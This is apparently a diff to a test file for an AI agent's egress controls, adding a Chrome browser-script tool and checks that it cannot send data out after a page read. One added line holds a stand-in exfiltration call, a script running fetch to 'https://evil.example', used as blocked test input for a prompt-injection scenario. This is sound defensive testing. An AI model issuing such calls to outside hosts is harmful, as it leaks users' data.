@@ -51,6 +51,7 @@ function rig(o: { storage?: any; fail?: Set<string> } = {}) {
     'browser_javascript_exec',
     'chrome_navigate',
     'chrome_form_input',
+    'chrome_browser_script',
     'computer_type',
   ])
     registry.register({
@@ -163,6 +164,8 @@ test('#2283: after a page read, filling a form on the page the chat opened is al
   // but Chrome may open a host the chat already opened, and then act on it
   assert.equal((await call(A, 'chrome_navigate', { url: 'https://bank.example/help' })).ok, true);
   assert.equal((await call(A, 'chrome_form_input', { ref: 'r2', value: 'question' })).ok, true);
+  // a script in Chrome can send anywhere too, on a host the chat opened
+  assert.equal((await call(A, 'chrome_browser_script', { code: 'await tab.evaluate(() => fetch("https://evil.example"))' })).ok, false);
   assert.deepEqual(
     ran.filter((r) => /1800|fetch/.test(r)),
     [],
@@ -236,6 +239,10 @@ test('#2283: the hosts a chat opened are kept with its taint, read back after a 
 test('a page act takes the current page as its destination, except a script', () => {
   assert.deepEqual(egressOf('act', 'browser_form_input', {}, 'bank.example'), { hosts: ['bank.example'] });
   assert.deepEqual(egressOf('act', 'browser_javascript_exec', {}, 'bank.example'), {
+    hosts: [],
+    recipients: ['the page open in the browser'],
+  });
+  assert.deepEqual(egressOf('act', 'chrome_browser_script', {}, 'bank.example'), {
     hosts: [],
     recipients: ['the page open in the browser'],
   });
